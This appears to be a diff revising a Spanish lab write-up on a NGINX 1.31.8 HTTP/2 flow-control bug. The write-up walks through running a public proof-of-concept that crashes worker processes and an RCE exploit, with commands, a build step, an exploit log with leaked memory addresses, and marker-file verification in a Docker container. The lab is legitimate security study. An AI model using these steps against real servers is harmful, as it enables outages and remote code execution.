@@ -1,3 +1,5 @@
+# NGINX2ROOT: explotación de una vulnerabilidad en NGINX 1.31.8
+
 ## Introducción
 
 El presente laboratorio tiene como objetivo estudiar una vulnerabilidad en NGINX 1.31.8 asociada con la gestión del control de flujo del protocolo HTTP/2, analizando sus consecuencias sobre la estabilidad del servicio, la integridad de la memoria y la posibilidad de ejecución remota de código (RCE).
@@ -6,17 +8,15 @@ HTTP/2 implementa mecanismos de control de flujo que permiten regular la cantida
 
 La vulnerabilidad estudiada se origina en un error de contabilización durante la liberación de recursos asociados a estos flujos. Bajo determinadas condiciones, este error puede producir inconsistencias en los valores utilizados para administrar las ventanas de transmisión, afectando posteriormente operaciones internas de copia de memoria.
 
-El laboratorio aborda dos manifestaciones de esta vulnerabilidad: la caída de un proceso trabajador de NGINX mediante un fallo de segmentación (SIGSEGV) y la ejecución remota de código como consecuencia de la corrupción de memoria.
+El laboratorio aborda dos manifestaciones de esta vulnerabilidad: la caída de un proceso worker de NGINX mediante un fallo de segmentación (SIGSEGV) y la ejecución remota de código como consecuencia de la corrupción de memoria.
 
-Desde el punto de vista técnico, el escenario permite abordar conceptos relacionados con HTTP/2, TLS, control de flujo, aritmética de enteros, gestión de memoria dinámica, ASLR y funcionamiento de los procesos trabajadores de NGINX.
+Desde el punto de vista técnico, el escenario permite abordar conceptos relacionados con HTTP/2, TLS, control de flujo, aritmética de enteros, gestión de memoria dinámica, ASLR y funcionamiento de los procesos worker de NGINX.
 
 El entorno se basa en contenedores Docker que ejecutan una imagen de producción de NGINX sin modificaciones en su código fuente. Esto permite estudiar el comportamiento de la vulnerabilidad sobre una implementación real del servidor, dentro de un entorno controlado, aislado y reproducible.
 
 El funcionamiento de esta vulnerabilidad, sus fundamentos técnicos y su relación con los mecanismos de control de flujo de HTTP/2 ya fueron abordados en un laboratorio anterior, cuya documentación se encuentra disponible en el repositorio [NGINX2ROOT – Vulnerabilidad crítica](https://github.com/kcnrtfm/NGINX2ROOT-Vulnerabilidad-cr-tica). El presente laboratorio da continuidad a ese trabajo, profundizando en las consecuencias de la vulnerabilidad y su impacto sobre la seguridad del servidor.
 
-
-
-### **Funcionamiento de la vulnerabilidad**
+## Funcionamiento de la vulnerabilidad
 
 - El cliente establece una conexión HTTPS con NGINX utilizando el protocolo HTTP/2.
 - HTTP/2 implementa un mecanismo de control de flujo basado en ventanas, que determinan cuántos bytes pueden transmitirse antes de requerir una actualización del espacio disponible.
@@ -28,7 +28,7 @@ El funcionamiento de esta vulnerabilidad, sus fundamentos técnicos y su relaci�
 - La corrupción de memoria resultante puede provocar un fallo de segmentación (`SIGSEGV`) en el proceso worker de NGINX, causando su terminación inesperada.
 - Bajo determinadas condiciones, esta corrupción de memoria también puede permitir la ejecución remota de código (RCE) en el servidor vulnerable.
 
-### requiistos
+## Requisitos del entorno
 
 Además de Docker, el documento establece requisitos específicos del entorno del sistema anfitrión:
 - Linux nativo con arquitectura x86-64.
@@ -39,7 +39,9 @@ Además de Docker, el documento establece requisitos específicos del entorno de
 - curl con soporte para HTTP/2.
 - pip 22.3 o superior.
 
-Donde se hace e lelabroatiro
+### Características del entorno de laboratorio
+
+La siguiente salida corresponde al sistema anfitrión utilizado en el laboratorio:
 
 ```
 $ uname -sm
@@ -54,24 +56,20 @@ Docker version 20.10.24+dfsg1, build 297e128
 
 ```
 
-Sin embargo, no aparecen las extensiones avx512f ni avx512vl. Por lo tanto, no cumple con los requisitos de CPU establecidos para la prueba de RCE.
+En la salida no aparecen las extensiones `avx512f` ni `avx512vl`. Por lo tanto, el entorno mostrado no acredita el cumplimiento de los requisitos de CPU establecidos para la prueba de RCE.
 
-Además, el sistema tiene una única CPU lógica disponible. Esto podría afectar el rendimiento, aunque el documento no establece una cantidad mínima de CPU.
+La salida muestra dos CPU lógicas disponibles. La documentación de referencia no establece una cantidad mínima de CPU.
 
+## Laboratorio de explotación
 
-
-## Laboratori ode explitacion Explotacion
-
-Cloanr repostiorio
+### Repositorio de referencia
 
 ```
 https://github.com/sfewer-r7/CVE-2026-123007.git
 cd CVE-2026-123007
 ```
 
-
-
-### Ejecutar el disparador del error de contabilización y del fallo del proceso
+### Prueba de concepto del error de contabilización y del fallo del proceso
 
 Esta prueba de concepto tiene como objetivo demostrar un error en la contabilidad interna de las ventanas de control de flujo de HTTP/2 en NGINX.
 
@@ -83,7 +81,7 @@ La prueba completa genera aproximadamente 60 GiB de tráfico de aplicación. Est
 
 Esta prueba demuestra corrupción de memoria y caída de un proceso worker, pero no demuestra ejecución remota de código (RCE).
 
-Se utiliza un contenedor para ejecutar el script en un entorno controlado, garantizando la disponibilidad de las versiones de Python y OpenSSL requeridas. Esto permite aislar las dependencias, evitar conflictos con el sistema anfitrión y garantizar la reproducibilidad de la prueba.
+Se utiliza un contenedor para ejecutar el script en un entorno controlado, utilizando una imagen con Python 3.10 y OpenSSL 3. Esto permite aislar las dependencias, evitar conflictos con el sistema anfitrión y facilitar la reproducibilidad de la prueba.
 
 ```
 docker run --rm -it \
@@ -101,9 +99,9 @@ cleanup over-credit confirmed; starting signed-window crash amplifier
 Nginx worker crashed in the signed-window memcpy consumer
 ```
 
-\- `cleanup over-credit confirmed; starting signed-window crash amplifier`: se confirmó el error de contabilidad. NGINX, durante la limpieza de un stream HTTP/2, restituyó más crédito del que correspondía a la ventana de control de flujo. A partir de ese momento, la prueba comienza a amplificar los efectos del error.
+- `cleanup over-credit confirmed; starting signed-window crash amplifier`: se confirmó el error de contabilidad. NGINX, durante la limpieza de un stream HTTP/2, restituyó más crédito del que correspondía a la ventana de control de flujo. A partir de ese momento, la prueba comienza a amplificar los efectos del error.
 
-\- `Nginx worker crashed in the signed-window memcpy consumer`: la prueba detectó la caída del proceso worker de NGINX, atribuida a una operación de copia de memoria (`memcpy`) afectada por el valor incorrecto de la ventana de control de flujo.
+- `Nginx worker crashed in the signed-window memcpy consumer`: la prueba detectó la caída del proceso worker de NGINX, atribuida a una operación de copia de memoria (`memcpy`) afectada por el valor incorrecto de la ventana de control de flujo.
 
 El primer mensaje confirma el error lógico. El segundo indica su consecuencia sobre el proceso de NGINX.
 
@@ -117,40 +115,40 @@ docker logs rapid7-nginx-h2-vendor | grep signal
 
 ### Prueba de concepto de ejecución remota de código (RCE)
 
-### Complacion del streamer
+#### Compilación del componente `streamer`
 
 `streamer` es un programa auxiliar escrito en C (`exploit/streamer.c`) utilizado por la prueba de ejecución remota de código (RCE).
 
 Su función es gestionar la generación y transmisión masiva de tráfico cifrado mediante TLS, utilizando OpenSSL directamente, con mayor eficiencia que Python.
 
-dependneicas
+Instalación de las dependencias:
 
 ```
 sudo apt install gcc libssl-dev
 ```
 
-Compilar 
+Compilación:
 
 ```
 cc -O2 -Wall -Wextra -Werror exploit/streamer.c -lcrypto -o exploit/streamer
 ```
 
-##### LAnzr pureba
+#### Ejecución de la prueba
 
-Para comprobar que la vulnerabilidad permite la ejecución remota de código (RCE), se utiliza como prueba la creación de un archivo marcador llamado `rapid7-nginx-h2-proof-01`  dentro del directorio `/tmp` del contenedor donde se ejecuta NGINX.
+Para comprobar que la vulnerabilidad permite la ejecución remota de código (RCE), se utiliza como prueba la creación de un archivo marcador llamado `rapid7-nginx-h2-proof-01` dentro del directorio `/tmp` del contenedor donde se ejecuta NGINX.
 
 La prueba consiste en verificar que dicho archivo no existe antes de ejecutar el exploit y comprobar posteriormente que ha sido creado. De esta manera, se obtiene una evidencia independiente de que el servidor vulnerable ha ejecutado un comando enviado por el cliente.
 
-El resultado esperado es:
+Antes de ejecutar la prueba, se verifica el contenido del directorio `/tmp`:
 
-```
+```text
 $ docker exec rapid7-nginx-h2-vendor ls -l /tmp
 total 8
 -rw-r--r-- 1 root root 1151 Dec  1 21:49 nginx-h2.crt
 -rw------- 1 root root 1708 Dec  1 21:49 nginx-h2.key
 ```
 
-esta salida indica que solo estan las lalves creads al moment ode crear el contendor.
+Esta salida muestra únicamente el certificado TLS y la clave privada generados al crear el contenedor. El archivo marcador todavía no existe.
 
 Es importante distinguir entre provocar un fallo en el proceso y conseguir la ejecución remota de código. Un fallo de segmentación, un mensaje de éxito del exploit o su código de salida no constituyen por sí mismos evidencia suficiente de RCE.
 
@@ -173,7 +171,7 @@ docker run --rm -it \
 
 No se requiere ningún script especial de verificación. El nombre del perfil conserva la denominación `golden` por razones históricas. Todos los archivos del perfil y los módulos necesarios para su ejecución se encuentran en el directorio `exploit/`. Se puede añadir el parámetro `--verbose` al comando del exploit para obtener información detallada de diagnóstico.
 
-A continuación, se muestra un ejemplo de la salida obtenida durante la validación realizada el 6 de noviembre de 2026. Las direcciones de memoria y los tiempos de ejecución variarán entre cada intento.
+A continuación, se muestra la salida de ejemplo de la validación original realizada el 6 de noviembre de 2026, incluida en la documentación de referencia; no corresponde al registro local de ejecución. Las direcciones de memoria y los tiempos de ejecución variarán entre cada intento.
 
 ```
 17:38:27 INFO starting exploit: target=https://127.0.0.1:19443 profile=golden-nginx-1.31.8-debian13-amd64 candidate_profiles=1 command_bytes=35
@@ -228,7 +226,9 @@ A continuación, se muestra un ejemplo de la salida obtenida durante la validaci
 17:41:36 INFO payload dispatched in 189.35s: H=0x58b6868bd3a0 nginx=0x58b6713b3840 libc=0x7402c4eaa000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
 ```
 
-ARchivos existentes ne elservidor
+#### Verificación de los resultados
+
+Archivos existentes en el servidor después de la prueba:
 
 ```
 $ docker exec rapid7-nginx-h2-vendor ls /tmp
@@ -237,13 +237,13 @@ nginx-h2.key
 rapid7-nginx-h2-proof-01
 ```
 
-Lsitar procesos y usuarios guros
+Identificación de los procesos de NGINX y de sus usuarios y grupos:
 
 ```
 docker top rapid7-nginx-h2-vendor -eo pid,user,uid,group,gid,args
 ```
 
-salida
+Salida:
 
 ```
 PID   USER  UID  GROUP    GID  COMMAND
@@ -254,14 +254,16 @@ PID   USER  UID  GROUP    GID  COMMAND
 1634  sshd  101  crontab  101
 ```
 
-informaicon del archivo generado
+Los nombres `sshd` y `crontab` corresponden a la resolución de los identificadores numéricos en el sistema anfitrión, no necesariamente a los nombres de usuario y grupo dentro del contenedor. Los procesos worker se ejecutan con UID y GID 101.
+
+Información del archivo generado:
 
 ```
 docker exec rapid7-nginx-h2-vendor stat -c '%u:%g %a %n' \
   /tmp/rapid7-nginx-h2-proof-01
 ```
 
-Salida
+Salida:
 
 ```
 101:101 644 /tmp/rapid7-nginx-h2-proof-01
@@ -271,6 +273,4 @@ Salida
 - **644:** permisos del archivo. Lectura y escritura para el propietario, y solo lectura para el grupo y otros usuarios.
 - **/tmp/rapid7-nginx-h2-proof-01:** ruta del archivo creado mediante la ejecución remota del comando.
 
-El archivo no existía antes de la prueba, esta salida constituye una **evidencia independiente de que se ha conseguido la ejecución remota de código (RCE) con los privilegios del proceso worker de NGINX**, sin necesidad de confiar en los mensajes generados por el propio exploit. 
-
-Proc
+Dado que el archivo no existía antes de la prueba, su creación constituye una **evidencia independiente de que se ha conseguido la ejecución remota de código (RCE) con los privilegios del proceso worker de NGINX**, sin necesidad de confiar en los mensajes generados por el propio exploit. 
